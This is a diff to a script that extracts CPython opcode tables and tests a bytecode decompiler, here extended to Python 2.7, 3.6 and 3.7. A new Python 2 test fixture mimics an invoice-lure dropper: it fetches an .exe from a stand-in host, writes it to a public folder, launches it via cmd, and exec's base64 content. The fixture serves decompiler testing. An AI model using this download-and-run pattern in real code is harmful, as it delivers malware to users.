@@ -7,12 +7,16 @@ then tests the reader against bytecode that interpreter produced.
 
 Usage (from the repo root)::
 
-    python scripts/pyc_opcodes.py                 # 3.8 … 3.14, interpreters via uv
+    python scripts/pyc_opcodes.py                 # 2.7, 3.6 … 3.14, interpreters via uv
+    python scripts/pyc_opcodes.py --python 2.7=/opt/py27/bin/python2.7 2.7
     python scripts/pyc_opcodes.py 3.15            # add / refresh one version
     python scripts/pyc_opcodes.py --check-only    # only the checks
 
 Interpreters come from ``uv`` (``uv python install 3.15`` downloads one) or,
-with ``--python 3.15=/path/to/python3.15``, from a path.
+with ``--python 3.15=/path/to/python3.15``, from a path. uv has no 2.7 / 3.6 /
+3.7: build them from the CPython sources (``git clone --branch v2.7.18
+https://github.com/python/cpython``, ``./configure --prefix=… && make install``,
+a few minutes each) and pass them with ``--python``.
 
 Adding a new CPython (e.g. 3.15):
 1. run ``python scripts/pyc_opcodes.py 3.15`` — the table is extracted and
@@ -38,21 +42,26 @@ from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent
 TABLE = ROOT / "docutracex" / "parsers" / "pyc_opcodes.json"
-DEFAULT = ["3.8", "3.9", "3.10", "3.11", "3.12", "3.13", "3.14"]
+DEFAULT = ["2.7", "3.6", "3.7", "3.8", "3.9", "3.10", "3.11", "3.12", "3.13", "3.14"]
 STDLIB_FILES = 120
 
 # Runs INSIDE each target interpreter: prints its opcode table as json.
 _EXTRACT = r'''
-import json, opcode, sys, importlib.util
-d = {"opmap": {k: v for k, v in opcode.opmap.items() if v < 256}, "have_argument": opcode.HAVE_ARGUMENT,
+import json, opcode, struct, sys
+try:
+    from importlib.util import MAGIC_NUMBER as M
+except ImportError:                       # 2.7 / old 3.x
+    import imp
+    M = imp.get_magic()
+d = {"opmap": dict((k, v) for k, v in opcode.opmap.items() if v < 256), "have_argument": opcode.HAVE_ARGUMENT,
      "hasjrel": sorted(opcode.hasjrel), "hasjabs": sorted(getattr(opcode, "hasjabs", [])),
-     "cmp_op": list(opcode.cmp_op), "magic": int.from_bytes(importlib.util.MAGIC_NUMBER[:2], "little")}
+     "cmp_op": list(opcode.cmp_op), "magic": struct.unpack("<H", M[:2])[0]}
 ce = getattr(opcode, "_inline_cache_entries", None)
 if isinstance(ce, dict):
-    d["cache"] = {k: n for k, n in ce.items() if n}
+    d["cache"] = dict((k, n) for k, n in ce.items() if n)
 elif ce is not None:
-    names = {v: k for k, v in opcode.opmap.items()}
-    d["cache"] = {names[i]: n for i, n in enumerate(ce) if n and i in names}
+    names = dict((v, k) for k, v in opcode.opmap.items())
+    d["cache"] = dict((names[i], n) for i, n in enumerate(ce) if n and i in names)
 nb = getattr(opcode, "_nb_ops", None)
 if nb:
     d["nb_ops"] = [s for _, s in nb]
@@ -92,6 +101,26 @@ for k, v in {"a": 1}.items():
 _EXPECT = ["import urllib.request as ur", "ur.urlopen(URL, timeout=10).read()", "with open(path, 'wb') as f:",
            "class Loader:", "def run(self, p):", "Popen(['cmd', '/c', 'start', p], stdout=PIPE, shell=True)",
            "for k, v in {'a': 1}.items():"]
+_TEST_PY2 = '''import os, base64
+import urllib2 as ur
+from subprocess import Popen, PIPE
+URL = "http://cdn-update.example.net/invoice/factura-2026-0187.exe"
+def fetch(path="C:/Users/Public/factura.exe"):
+    data = ur.urlopen(URL, timeout=10).read()
+    with open(path, "wb") as f:
+        f.write(data)
+    return path
+class Loader:
+    def run(self, p):
+        Popen(["cmd", "/c", "start", p], stdout=PIPE, shell=True)
+for k, v in {"a": 1}.items():
+    print "%s=%r" % (k, v)
+exec base64.b64decode("cHJpbnQgJ0ZhY3R1cmEgMjAyNi0wMTg3Jw==")
+'''
+_EXPECT_PY2 = ["import urllib2 as ur", "ur.urlopen(URL, timeout=10).read()", "with open(path, 'wb') as f:",
+               "class Loader:", "def run(self, p):", "Popen(['cmd', '/c', 'start', p], stdout=PIPE, shell=True)",
+               "for k, v in {'a': 1}.items():", "print ('%s=%r' % (k, v))",
+               "exec base64.b64decode('cHJpbnQgJ0ZhY3R1cmEgMjAyNi0wMTg3Jw==')"]
 
 
 def interpreter(ver: str, given: dict[str, str]) -> list[str] | None:
@@ -121,12 +150,13 @@ def check(ver: str, cmd: list[str]) -> bool:
 
     with tempfile.TemporaryDirectory() as td:
         test = Path(td) / "test.py"
-        test.write_text(_TEST)
+        py2 = ver.startswith("2.")
+        test.write_text(_TEST_PY2 if py2 else _TEST)
         out = Path(td) / "pyc"
         out.mkdir()
         run_in(cmd, _COMPILE, str(out), str(test), str(STDLIB_FILES))
         res = pyc_disasm.decompile((out / "test.pyc").read_bytes())
-        missing = [e for e in _EXPECT if e not in res["source"]]
+        missing = [e for e in (_EXPECT_PY2 if py2 else _EXPECT) if e not in res["source"]]
         errors, unknown = 0, collections.Counter()
         files = sorted(out.glob("*.pyc"))
         for f in files:
